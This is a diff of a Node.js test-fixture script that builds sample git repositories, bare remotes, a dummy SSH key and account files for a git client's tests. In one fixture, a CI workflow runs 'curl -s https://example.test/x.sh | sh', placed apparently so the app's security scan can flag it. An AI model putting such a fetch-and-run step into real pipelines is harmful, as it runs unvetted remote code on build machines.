@@ -8,7 +8,7 @@ const { execFileSync } = require('node:child_process');
 const fs = require('node:fs');
 const path = require('node:path');
 
-const IDS = { main: 'fixtureMain01', empty: 'fixtureEmpty01', missing: 'fixtureMissing01', plain: 'fixturePlain01', broken: 'fixtureBroken01' };
+const IDS = { main: 'fixtureMain01', empty: 'fixtureEmpty01', missing: 'fixtureMissing01', plain: 'fixturePlain01', broken: 'fixtureBroken01', gh: 'fixtureGitHub01', org: 'fixtureOrg0001', noid: 'fixtureNoIdent1', push: 'fixturePush0001', ruled: 'fixtureRuled001', pull: 'fixturePull0001' };
 
 function build(dir) {
   fs.rmSync(dir, { recursive: true, force: true });
@@ -103,13 +103,156 @@ function build(dir) {
   const broken = path.join(repos, 'broken');
   write(broken, '.git', 'gitdir: nowhere\n');
 
-  const record = (id, name, p) => ({ id, name, path: p, addedAt: '2024-01-01T00:00:00.000Z', settings: { runHooks: false, allowSystemCredentials: false, allowSavedCredentials: false } });
+  // Built last, so the repositories above keep their commit ids.
+  // gh: a GitHub repository of the active account (octo), with its own SSH key; something staged.
+  // org: a GitHub repository of an organisation that the other, inactive account belongs to.
+  // noid: name and email set empty, so committing needs an identity.
+  const small = (name, remote) => {
+    const r = path.join(repos, name);
+    fs.mkdirSync(r);
+    git(r, 'init', '-q', '-b', 'main');
+    git(r, 'config', 'user.name', 'Fixture Author');
+    git(r, 'config', 'user.email', 'author@fixture.test');
+    write(r, 'a.txt', 'a\n');
+    git(r, 'add', '-A');
+    git(r, 'commit', '-q', '-m', 'First');
+    if (remote) git(r, 'remote', 'add', 'origin', remote);
+    write(r, 'b.txt', 'b\n');
+    git(r, 'add', 'b.txt');
+    return r;
+  };
+  const gh = small('gh', 'https://github.com/octo/app.git');
+  const org = small('org', 'git@github.com:Acme/tool.git');
+  const noid = small('noid', null);
+  git(noid, 'config', 'user.name', '');
+  git(noid, 'config', 'user.email', '');
+  // An unencrypted OpenSSH key (only its public part is ever read).
+  const sshString = (b) => {
+    const n = Buffer.alloc(4);
+    n.writeUInt32BE(b.length);
+    return Buffer.concat([n, b]);
+  };
+  const keyBlob = Buffer.concat([Buffer.from('openssh-key-v1\0', 'latin1'), sshString(Buffer.from('none')), sshString(Buffer.from('none')), sshString(Buffer.alloc(0)), Buffer.from([0, 0, 0, 1]), sshString(Buffer.from('fixture public key'))]);
+  const keyFile = path.join(userData, 'keys', 'id_fixture');
+  fs.mkdirSync(path.dirname(keyFile), { recursive: true });
+  fs.writeFileSync(keyFile, `-----BEGIN OPENSSH PRIVATE KEY-----\n${keyBlob.toString('base64')}\n-----END OPENSSH PRIVATE KEY-----\n`);
+  const account = (id, login, name, orgs) => ({ id, login, name, orgs, addedAt: '2024-01-01T00:00:00.000Z', lastVerifiedAt: null, apiBaseUrl: 'https://api.github.com' });
+  fs.writeFileSync(
+    path.join(userData, 'accounts.json'),
+    JSON.stringify({ version: 1, activeAccountId: 'acctOcto0001', accounts: [account('acctOcto0001', 'octo', 'Octo Cat', []), account('acctSecond01', 'second', null, ['acme'])], signedOut: [] }, null, 2),
+  );
+
+  // push: a clone of a local bare remote: main is one commit ahead of origin/main; topic has no
+  // upstream; feature tracks origin/main under another name; one untracked file.
+  // ruled: its remote's pre-receive hook answers like GitHub's repository rules (GH013).
+  const remotes = path.join(dir, 'remotes');
+  fs.mkdirSync(remotes);
+  const bare = (name) => {
+    const b = path.join(remotes, `${name}.git`);
+    git(remotes, 'init', '-q', '--bare', '-b', 'main', b);
+    return b;
+  };
+  const pushRemote = bare('push');
+  const push = small('push', pushRemote);
+  git(push, 'commit', '-q', '-m', 'Second');
+  git(push, 'push', '-q', '-u', 'origin', 'main');
+  write(push, 'c.txt', 'c\n');
+  git(push, 'add', 'c.txt');
+  git(push, 'commit', '-q', '-m', 'Third (not pushed)');
+  git(push, 'branch', '-q', 'topic');
+  git(push, 'branch', '-q', '--track', 'feature', 'origin/main');
+  write(push, 'notes.txt', 'not committed\n');
+  const ruledRemote = bare('ruled');
+  const ruled = small('ruled', ruledRemote);
+  git(ruled, 'commit', '-q', '-m', 'Second');
+  git(ruled, 'push', '-q', '-u', 'origin', 'main');
+  fs.writeFileSync(path.join(ruled, 'tool.bin'), Buffer.from([0, 1, 2, 3]));
+  git(ruled, 'add', 'tool.bin');
+  git(ruled, 'commit', '-q', '-m', 'Add tool');
+  fs.writeFileSync(
+    path.join(ruledRemote, 'hooks', 'pre-receive'),
+    [
+      '#!/bin/sh',
+      'read old new ref',
+      'echo "error: GH013: Repository rule violations found for $ref." >&2',
+      'echo "Review all repository rules at https://github.com/octo/app/rules?ref=main" >&2',
+      'echo "" >&2',
+      'echo "- Changes must be made through a pull request." >&2',
+      'echo "" >&2',
+      'echo "- Commits must have verified signatures." >&2',
+      'echo "  Found 1 violation:" >&2',
+      'echo "" >&2',
+      'echo "  $new" >&2',
+      'echo "" >&2',
+      'echo "- Restricted file extension: .bin files may not be pushed." >&2',
+      'exit 1',
+      '',
+    ].join('\n'),
+    { mode: 0o755 },
+  );
+
+  // pull: its remote moved on after the last fetch. Remote main gained a CI workflow (flagged by the
+  // scan); side changes a.txt like the local clash branch; safe only adds docs; orphan shares no
+  // history; old was deleted on the remote after it was fetched. Local branches, all from Second:
+  // diverged (own commit, tracks origin/main), clash (tracks origin/side), safe, orphaned (tracks
+  // origin/orphan), lonely (no upstream), gone (tracks origin/old).
+  const pullRemote = bare('pull');
+  const pull = small('pull', pullRemote);
+  git(pull, 'commit', '-q', '-m', 'Second');
+  git(pull, 'push', '-q', '-u', 'origin', 'main');
+  const writer = path.join(remotes, 'pull-writer');
+  git(remotes, 'clone', '-q', pullRemote, writer);
+  const base = git(writer, 'rev-parse', 'HEAD').trim();
+  write(writer, '.github/workflows/ci.yml', 'on: push\njobs:\n  build:\n    runs-on: ubuntu-latest\n    steps:\n      - run: curl -s https://example.test/x.sh | sh\n');
+  git(writer, 'add', '-A');
+  git(writer, 'commit', '-q', '-m', 'Add CI');
+  write(writer, 'd.txt', 'd\n');
+  git(writer, 'add', '-A');
+  git(writer, 'commit', '-q', '-m', 'Add d');
+  git(writer, 'push', '-q', 'origin', 'main');
+  const remoteBranch = (name, file, text, message) => {
+    git(writer, 'checkout', '-q', '-b', name, base);
+    write(writer, file, text);
+    git(writer, 'add', '-A');
+    git(writer, 'commit', '-q', '-m', message);
+    git(writer, 'push', '-q', 'origin', name);
+  };
+  remoteBranch('side', 'a.txt', 'remote a\n', 'Change a remotely');
+  remoteBranch('safe', 'notes.md', '# Notes\n', 'Docs');
+  remoteBranch('old', 'old.txt', 'old\n', 'Old work');
+  git(writer, 'checkout', '-q', '--orphan', 'orphan');
+  git(writer, 'rm', '-rq', '--cached', '.');
+  write(writer, 'z.txt', 'z\n');
+  git(writer, 'add', 'z.txt');
+  git(writer, 'commit', '-q', '-m', 'Unrelated start');
+  git(writer, 'push', '-q', 'origin', 'orphan');
+  git(pull, 'fetch', '-q', 'origin');
+  git(pull, 'update-ref', 'refs/remotes/origin/main', base);
+  const localBranch = (name, upstream, file, text) => {
+    git(pull, 'branch', '-q', name, base);
+    if (upstream) git(pull, 'branch', '-q', '-u', upstream, name);
+    if (!file) return;
+    git(pull, 'checkout', '-q', name);
+    write(pull, file, text);
+    git(pull, 'add', '-A');
+    git(pull, 'commit', '-q', '-m', `Local ${name}`);
+    git(pull, 'checkout', '-q', 'main');
+  };
+  localBranch('diverged', 'origin/main', 'e.txt', 'e\n');
+  localBranch('clash', 'origin/side', 'a.txt', 'local a\n');
+  localBranch('safe', 'origin/safe');
+  localBranch('orphaned', 'origin/orphan');
+  localBranch('lonely', null);
+  localBranch('gone', 'origin/old');
+  git(writer, 'push', '-q', 'origin', '--delete', 'old');
+
+  const record = (id, name, p, extra = {}) => ({ id, name, path: p, addedAt: '2024-01-01T00:00:00.000Z', settings: { runHooks: false, allowSystemCredentials: false, allowSavedCredentials: false, ...extra } });
   fs.writeFileSync(
     path.join(userData, 'repositories.json'),
     JSON.stringify(
       {
         version: 1,
-        repos: [record(IDS.main, 'main', main), record(IDS.empty, 'empty', empty), record(IDS.missing, 'missing', path.join(repos, 'does-not-exist')), record(IDS.plain, 'plain', plain), record(IDS.broken, 'broken', broken)],
+        repos: [record(IDS.main, 'main', main), record(IDS.empty, 'empty', empty), record(IDS.missing, 'missing', path.join(repos, 'does-not-exist')), record(IDS.plain, 'plain', plain), record(IDS.broken, 'broken', broken), record(IDS.gh, 'gh', gh, { sshKeyPath: keyFile, commitSigning: 'signed' }), record(IDS.org, 'org', org), record(IDS.noid, 'noid', noid), record(IDS.push, 'push', push), record(IDS.ruled, 'ruled', ruled), record(IDS.pull, 'pull', pull)],
       },
       null,
       2,
